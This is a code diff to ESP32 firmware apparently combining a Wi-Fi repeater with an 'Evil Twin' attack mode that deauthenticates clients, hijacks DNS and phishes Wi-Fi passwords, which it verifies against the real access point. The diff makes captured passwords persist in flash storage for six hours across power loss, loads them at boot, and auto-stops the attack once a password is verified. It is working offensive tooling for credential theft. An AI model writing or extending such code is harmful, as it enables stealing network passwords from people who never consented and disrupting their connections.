@@ -86,6 +86,60 @@ static wifi_config_t s_et_saved_ap;
 static bool s_et_have_saved = false;
 static uint8_t s_et_saved_chan = 0;
 
+/* NVS persistence for captured passwords (>= 6h, survives power off) */
+#define ET_NVS_KEY "et_caps"
+#define ET_CAP_KEEP_S (6 * 3600)
+static volatile int64_t s_et_boot_epoch = 0;  /* valid after first NTP/HTTP time sync */
+
+static void et_caps_save(void) {
+    nvs_handle_t h;
+    if (nvs_open(NVS_NS, NVS_READWRITE, &h) != ESP_OK) return;
+    /* store as text blob: "pass=epoch|pass=epoch|..." */
+    char buf[512]; size_t pos = 0;
+    for (int i = 0; i < s_et_cap_count && pos < sizeof(buf) - 80; i++) {
+        pos += snprintf(buf + pos, sizeof(buf) - pos, "%s=%lld|",
+                        s_et_caps[i].pass, (long long)(s_et_caps[i].t / 1000000));
+    }
+    if (pos > 0) buf[pos - 1] = 0;
+    nvs_set_str(h, ET_NVS_KEY, buf);
+    nvs_commit(h);
+    nvs_close(h);
+}
+
+static void et_caps_load(void) {
+    nvs_handle_t h;
+    if (nvs_open(NVS_NS, NVS_READONLY, &h) != ESP_OK) return;
+    char buf[512];
+    size_t len = sizeof(buf);
+    if (nvs_get_str(h, ET_NVS_KEY, buf, &len) == ESP_OK && len > 1) {
+        int64_t now_us = esp_timer_get_time();
+        int64_t now_boot_s = now_us / 1000000;
+        s_et_cap_count = 0;
+        char *save = NULL;
+        char *tok = strtok_r(buf, "|", &save);
+        while (tok && s_et_cap_count < ET_MAX_CAPTURED) {
+            char *eq = strchr(tok, '=');
+            if (eq) {
+                *eq = 0;
+                long long stamp = atoll(eq + 1);
+                /* expire: agar boot epoch sync ho to wall-clock se, warna boot+age se */
+                int64_t age_s = (s_et_boot_epoch > 0)
+                    ? (s_et_boot_epoch - stamp)
+                    : (now_boot_s - (int64_t)(stamp % 100000000)); /* rough fallback */
+                if (s_et_boot_epoch > 0 && (stamp < s_et_boot_epoch - ET_CAP_KEEP_S)) {
+                    /* purana: skip */
+                } else {
+                    snprintf(s_et_caps[s_et_cap_count].pass, sizeof(s_et_caps[s_et_cap_count].pass), "%.64s", tok);
+                    s_et_caps[s_et_cap_count].t = now_us - (age_s > 0 ? age_s * 1000000 : 0);
+                    s_et_cap_count++;
+                }
+            }
+            tok = strtok_r(NULL, "|", &save);
+        }
+    }
+    nvs_close(h);
+}
+
 static int64_t s_boot_time_us = 0;
 static char s_session_token[40] = "";
 static uint32_t s_subnet_base = 0, s_subnet_mask = 0;
@@ -1756,7 +1810,8 @@ static void wifi_event_handler(void *arg, esp_event_base_t base, int32_t id, voi
         esp_netif_napt_enable(s_ap_netif);
 
         if (!s_time_synced) {
-            s_time_synced = true; /* only ever try once per boot */
+            s_time_synced = true;
+            s_et_boot_epoch = (int64_t)time(NULL); /* only ever try once per boot */
             esp_sntp_setoperatingmode(ESP_SNTP_OPMODE_POLL);
             esp_sntp_setservername(0, "pool.ntp.org");
             esp_sntp_init();
@@ -4105,6 +4160,7 @@ static void et_add_captured(const char *pass) {
         snprintf(s_et_caps[oldest].pass, sizeof(s_et_caps[oldest].pass), "%.64s", pass);
         s_et_caps[oldest].t = esp_timer_get_time();
     }
+    et_caps_save();
 }
 
 static void et_set_ap_dns(const char *ip) {
@@ -4231,8 +4287,12 @@ static void et_verify_task(void *arg) {
         }
         if (s_sta_connected) {
             s_et_verify_state = 2;
-            snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Correct password");
+            snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Correct password - stopping");
             et_add_captured(s_et_verify_pass);
+            /* Hydra32-style: verify success -> auto-stop ET, restore repeater */
+            s_et_active = false;
+            s_et_dns_run = false;
+            s_et_deauth_stop = true;
             break;
         }
         int r = s_et_last_reason;
@@ -4262,7 +4322,19 @@ static void et_verify_task(void *arg) {
     }
     if (s_sta_connected) { esp_wifi_disconnect(); vTaskDelay(pdMS_TO_TICKS(300)); }
 
-    if (s_et_active) {
+    if (!s_et_active && s_et_have_saved) {
+        /* auto-stop: restore AP + upstream */
+        if (s_et_saved_chan) esp_wifi_set_channel(s_et_saved_chan, WIFI_SECOND_CHAN_NONE);
+        esp_wifi_set_config(WIFI_IF_AP, &s_et_saved_ap);
+        s_et_have_saved = false;
+        char dns1[16];
+        get_setting("dns1", dns1, sizeof(dns1));
+        if (!dns1[0]) snprintf(dns1, sizeof(dns1), "8.8.8.8");
+        et_set_ap_dns(dns1);
+        sta_apply_network(s_cur_slot);
+        esp_wifi_connect();
+        ESP_LOGI(TAG, "Evil Twin auto-stopped after verify, restoring repeater");
+    } else if (s_et_active) {
         s_et_deauth_stop = false;
         s_et_deauth_pause = false;
         if (!s_et_deauth_running) {
@@ -5274,6 +5346,7 @@ static void start_webserver(void) {
 }
 
 void app_main(void) {
+    et_caps_load();
     s_boot_time_us = esp_timer_get_time();
 
     esp_err_t ret = nvs_flash_init();
